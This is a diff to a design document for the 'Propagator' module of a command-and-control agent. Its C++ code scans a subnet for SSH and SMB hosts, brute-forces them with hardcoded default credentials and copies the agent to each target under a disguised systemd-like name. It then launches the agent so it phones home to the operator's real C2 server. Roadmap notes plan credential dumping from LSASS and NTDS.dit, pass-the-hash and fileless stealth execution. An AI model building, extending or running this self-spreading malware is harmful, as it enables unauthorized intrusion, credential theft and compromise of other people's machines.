@@ -42,16 +42,23 @@ enum class Command : uint8_t {
 
 ## 3. Execute Method
 
+The C2 endpoint is passed from the agent's own connection state so deployed
+agents phone home to the **real** server (fix B.4.1 — previously hardcoded to
+`127.0.0.1`, which pointed back at the target itself).
+
 ```cpp
-Result Propagator::execute(Command cmd, const std::string& target) {
+Result Propagator::execute(Command cmd, const std::string& target,
+                           const std::string& c2_ip, uint16_t c2_port) {
     switch (cmd) {
         case Command::SCAN:   return scan();
         case Command::BRUTE:  return brute(target);
-        case Command::DEPLOY: return deploy(target);
+        case Command::DEPLOY: return deploy(target, c2_ip, c2_port);
     }
     return {false, "Unknown command"};
 }
 ```
+
+The caller (`Agent::handlePropagation`) supplies `m_server_ip`/`m_server_port`.
 
 ### Result Structure
 
@@ -82,36 +89,37 @@ m_transport.sendPacket(PROPAGATE_RES, std::string(payload.begin(), payload.end()
 
 ```cpp
 Result Propagator::scan() {
-    const std::string subnet = "172.17.0.0/16";  // Docker bridge default
-    std::string output;
+    ShellExecutor shell;
+    std::stringstream output;
 
-    // Primary: arp-scan
-    output = runProcess("arp-scan " + subnet + " 2>/dev/null");
+    // ARP scan on Docker subnet using standard system tools
+    std::string cmd = "arp-scan " + std::string(DEFAULT_SUBNET) + " 2>/dev/null || "
+                      "nmap -sn " + std::string(DEFAULT_SUBNET) + " 2>/dev/null || "
+                      "ping -c 1 -W 1 172.17.0.1 2>/dev/null; "
+                      "echo '---'; "
+                      "arp -a 2>/dev/null || arp 2>/dev/null || true";
 
-    // Fallback: nmap
-    if (output.empty())
-        output = runProcess("nmap -sn " + subnet + " 2>/dev/null");
+    ShellExecutor::Result result = shell.execute(cmd);
 
-    // Fallback: ping scan of common offsets
-    if (output.empty())
-        output = runProcess("for i in $(seq 1 254); do "
-                            "ping -c1 -W1 172.17.0.$i 2>/dev/null & "
-                            "done; wait; arp -a 2>/dev/null");
+    // Port scan common ports on discovered hosts
+    std::string port_scan = "for ip in $(arp -a 2>/dev/null | awk '{print $2}' | tr -d '()' || "
+                            "echo '172.17.0.1'); do "
+                            "  for port in 22 445; do "
+                            "    nc -z -w 1 \"$ip\" \"$port\" 2>/dev/null && "
+                            "    echo \"$ip:$port open\"; "
+                            "  done; "
+                            "done 2>/dev/null || true";
 
-    // Port scan discovered hosts
-    output += runProcess("arp -a 2>/dev/null | "
-                         "awk '{print $2}' | "
-                         "while read ip; do "
-                         "  nc -zv -w2 $ip 22 445 2>&1; "
-                         "done");
+    ShellExecutor::Result ports = shell.execute(port_scan);
 
-    bool found = output.find("open") != std::string::npos
-              || output.find("ssh") != std::string::npos;
-    return {found, output};
+    output << result.output << "\n" << ports.output;
+    return {result.success, output.str()};
 }
 ```
 
-The `runProcess` helper (local to Propagator.cpp) forks + execvp + reads from a pipe, with a 30-second timeout via `alarm()`.
+> **B.4.2 (roadmap):** this shell-command discovery is the loudest possible method
+> and will be replaced by native-API enumeration (`GetIpNetTable2` /
+> `getifaddrs` + ARP).
 
 ---
 
@@ -119,73 +127,119 @@ The `runProcess` helper (local to Propagator.cpp) forks + execvp + reads from a 
 
 ```cpp
 Result Propagator::brute(const std::string& target) {
-    // 6 hardcoded credential pairs
+    ShellExecutor shell;
+    std::stringstream output;
+
+    // Hardcoded credential pairs for demonstration
     const std::vector<std::pair<std::string, std::string>> creds = {
         {"root", "root"}, {"root", "admin"},
         {"admin", "admin"}, {"admin", "password"},
-        {"user", "user"}, {"test", "test"}
+        {"user", "user"}, {"test", "test"},
     };
 
     for (const auto& [user, pass] : creds) {
-        // Try SSH first
-        std::string cmd = "sshpass -p '" + pass + "' ssh -o StrictHostKeyChecking=no "
-                          "-o ConnectTimeout=5 " + user + "@" + target +
-                          " 'id' 2>/dev/null";
-        std::string out = runProcess(cmd);
-        if (!out.empty()) {
-            return {true, "SSH success: " + user + ":" + pass + "\n" + out};
+        // SSH brute
+        {
+            std::string cmd = "SSHPASS=" + pass + " sshpass -e ssh " + kSshOptions +
+                              "3 " + user + "@" + target +
+                              " 'id' 2>/dev/null";
+            ShellExecutor::Result r = shell.execute(cmd);
+            if (r.success) {
+                output << "[SSH] " << user << ":" << pass << " @ " << target
+                       << " — SUCCESS\n" << r.output << "\n";
+                return {true, output.str()};
+            }
         }
 
-        // Try SMB if SSH failed
-        cmd = "smbclient -L " + target + " -U " + user + "%" + pass + " 2>/dev/null";
-        out = runProcess(cmd);
-        if (!out.empty()) {
-            return {true, "SMB success: " + user + ":" + pass + "\n" + out};
+        // SMB brute
+        {
+            std::string cmd = "smbclient -L //" + target +
+                              " -U " + user + "%" + pass +
+                              " -N -t 3 2>/dev/null";
+            ShellExecutor::Result r = shell.execute(cmd);
+            if (r.success && r.output.find("NT_STATUS") == std::string::npos) {
+                output << "[SMB] " << user << ":" << pass << " @ " << target
+                       << " — SUCCESS\n" << r.output << "\n";
+                return {true, output.str()};
+            }
         }
     }
 
-    return {false, "No valid credentials found"};
+    output << "No valid credentials found for " << target;
+    return {false, output.str()};
 }
 ```
+
+> **B.4.5/6 (roadmap):** the 6 hardcoded pairs will be replaced by credential
+> dumping (LSASS/SAM/NTDS.dit) plus Pass-the-Hash / Pass-the-Ticket reuse.
+
 
 ---
 
 ## 6. DEPLOY (Command 2) — Agent Deployment
 
 ```cpp
-Result Propagator::deploy(const std::string& target) {
-    // First, run brute to get valid credentials
+Result Propagator::deploy(const std::string& target,
+                          const std::string& c2_ip, uint16_t c2_port) {
+    ShellExecutor shell;
+    std::stringstream output;
+
+    // Discover SSH credentials first
     Result brute_result = brute(target);
     if (!brute_result.success) {
-        return {false, "No credentials to deploy with"};
+        output << "Deploy failed: no credentials for " << target << "\n";
+        return {false, output.str()};
     }
 
-    // Parse user:pass from brute output
-    // "SSH success: root:root\nuid=0(root)..."
-    std::string line = brute_result.output.substr(0, brute_result.output.find('\n'));
-    // Extract user:pass from "SSH success: user:pass"
-    auto colon_pos = line.rfind(':');
-    auto space_pos = line.rfind(' ', colon_pos - 1);
-    std::string user = line.substr(space_pos + 1, colon_pos - space_pos - 1);
-    std::string pass = line.substr(colon_pos + 1);
+    // Extract user:pass from brute output
+    // Format: [SSH] user:pass @ target — SUCCESS
+    std::string brute_out = brute_result.output;
+    auto ssh_marker = brute_out.find("[SSH]");
+    if (ssh_marker == std::string::npos) {
+        output << "Deploy failed: no SSH credential found\n";
+        return {false, output.str()};
+    }
+    auto colon = brute_out.find(':', ssh_marker + 5);
+    auto space = brute_out.find(' ', colon + 1);
+    std::string user = brute_out.substr(ssh_marker + 5, colon - ssh_marker - 5);
+    std::string pass = brute_out.substr(colon + 1, space - colon - 1);
 
-    // SCP agent binary to target
-    // The agent binary path is determined at compile time
-    std::string scp_cmd = "sshpass -p '" + pass + "' scp -o StrictHostKeyChecking=no "
-                          "'" + m_agent_path + "' " + user + "@" + target +
-                          ":/tmp/.systemd-update 2>/dev/null";
-    runProcess(scp_cmd);
+    // Upload agent via SCP
+    std::string scp_cmd = "SSHPASS=" + pass + " sshpass -e scp " + kSshOptions +
+                          "10 \"" + self_path + "\" " + user + "@" + target +
+                          ":" + kRemoteAgentPath + " 2>/dev/null";
+    ShellExecutor::Result r = shell.execute(scp_cmd);
+    output << "[SCP] " << (r.success ? "OK" : "FAILED") << "\n";
+    if (!r.success) {
+        return {false, output.str()};
+    }
 
-    // SSH: chmod + execute
-    std::string exec_cmd = "sshpass -p '" + pass + "' ssh -o StrictHostKeyChecking=no "
-                           + user + "@" + target +
-                           " 'chmod +x /tmp/.systemd-update && "
-                           "nohup /tmp/.systemd-update 127.0.0.1 4242 >/dev/null 2>&1 &'"
-                           " 2>/dev/null";
-    std::string out = runProcess(exec_cmd);
-    return {true, "Deployed to " + target + "\n" + out};
+    // Execute remotely: chmod + launch with the REAL C2 endpoint (B.4.1)
+    std::string cmd = buildRemoteExecCmd(user, pass, target,
+                                         kRemoteAgentPath, c2_ip, c2_port);
+    ShellExecutor::Result exec = shell.execute(cmd);
+    output << "[SSH_EXEC] " << (exec.success ? "OK" : "FAILED") << "\n";
+    return {exec.success, output.str()};
+}
+
+// Pure string builder — unit-testable without spawning SSH/SCP.
+std::string Propagator::buildRemoteExecCmd(const std::string& user,
+                                           const std::string& pass,
+                                           const std::string& target,
+                                           const std::string& remote_path,
+                                           const std::string& c2_ip,
+                                           uint16_t c2_port) {
+    return "SSHPASS=" + pass + " sshpass -e ssh " + kSshOptions +
+           "10 " + user + "@" + target +
+           " 'chmod +x " + remote_path + " && nohup " + remote_path + " " +
+           c2_ip + " " + std::to_string(c2_port) + " >/dev/null 2>&1 &' 2>/dev/null";
 }
 ```
+
+> **B.4.3 (roadmap):** SCP+SSH with a file on disk will be replaced by fileless
+> LOTL execution (WMI `Win32_Process::Create` / WinRM on Windows, SSH `exec`
+> piped to `bash -s` on Linux).
+
 
 ---
 
